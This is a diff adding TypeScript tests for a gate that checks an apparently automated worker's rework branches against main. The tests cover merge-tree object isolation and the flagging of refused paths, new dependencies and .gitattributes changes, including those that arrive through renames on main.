+      const remake = asked.find((x) => x.args.includes("merge-tree"));
+      await ok(() => remake !== undefined && JSON.stringify(remake.args) === JSON.stringify(["-C", bare, ...mergeTreeArgs(H, N)]) && remake.env?.GIT_ALTERNATE_OBJECT_DIRECTORIES === `"${resolve(bare, "objects")}"` && typeof remake.env.GIT_OBJECT_DIRECTORY === "string" && !remake.env.GIT_OBJECT_DIRECTORY.startsWith(bare) && remake.env.HOME === dirname(remake.env.GIT_OBJECT_DIRECTORY), `the remake is round.ts mergeTreeArgs of the gated head then main, its objects written apart, the bare repository's read as an alternate, its HOME the directory holding them (${JSON.stringify(remake?.args.slice(2))})`);
+
+      // A round's net change against main is read for refused paths, dependency files and the files GitHub renders
+      // (review pass 1): main renames a file the worker edited into one, and the worker's edit lands there through the
+      // merge alone. The base's merge alike.
+      for (const [to, name] of [["scripts/agent-runner/README.md", "no refused path in the diff"], ["lib/package.json", "no new dependency"], ["lib/.gitattributes", "no file GitHub reads to render the branch"]] as const) {
+        const into = movedTo(to);
+        const intoMerge = mergeOf(rH2, [into], STEP7);
+        git(["-C", bare, "update-ref", GITHUB_MAIN_REF, into], fixture);
+        const g = step7({ base: R, branch: intoMerge, ciBase: into, runnerMerge: { commit: intoMerge, head: rH2, main: into } });
+        // The round's base merge the same way: the worker's commit over a base that merged that main.
+        const baseMerge = mergeOf(rH2, [into], "[core] Merge main into the PR's head for rework round 2 (SMD-9)");
+        const overBase = commitOn(baseMerge, { "feature.txt": "round 2's change\n" }, "[core] rework round 2 (SMD-9)");
+        const atBase = gate(input({ base: baseMerge, branch: overBase, ciBase: into }));
+        git(["-C", bare, "update-ref", GITHUB_MAIN_REF, eN], fixture);
+        const said = check(g, name)?.detail ?? "";
+        await ok(() => !g.pass && said.includes(`${to}`) && said.includes(`[${AGAINST_MAIN}]`) && check(g, RUNNER_MERGE_TREE_CHECK)?.pass === true && !atBase.pass && check(atBase, name)?.detail.includes(`[${AGAINST_MAIN}]`) === true, `main renaming a file the worker edited to ${to}: "${name}" fails on the branch's change against main, through step 7's merge and the round's base merge alike (${said} | ${failing(atBase).join(", ")})`);
+      }
+
+      // A first run, and a round with no step 7 merge, read exactly as before: the field omitted or undefined.
+      const calls: string[][] = [];
+      const logged = (over: Partial<GateInput>) => { calls.length = 0; const r = gate(input({ deps: deps({ git: (args) => { calls.push(args); return git(args, fixture); } }), ...over })); return JSON.stringify([r, calls]); };
+      await ok(() => logged({}) === logged({ runnerMerge: undefined }) && logged({ base: R, branch: H, ciBase: roundMain }) === logged({ base: R, branch: H, ciBase: roundMain, runnerMerge: undefined }), "with no merge told of, the checks and every git call are the same whether the field is absent or undefined, a first run's and a round's");
+      git(["-C", bare, "update-ref", "-d", GITHUB_MAIN_REF], fixture);
     });
 
     await section("the gate fails each bad branch or diff", async () => {
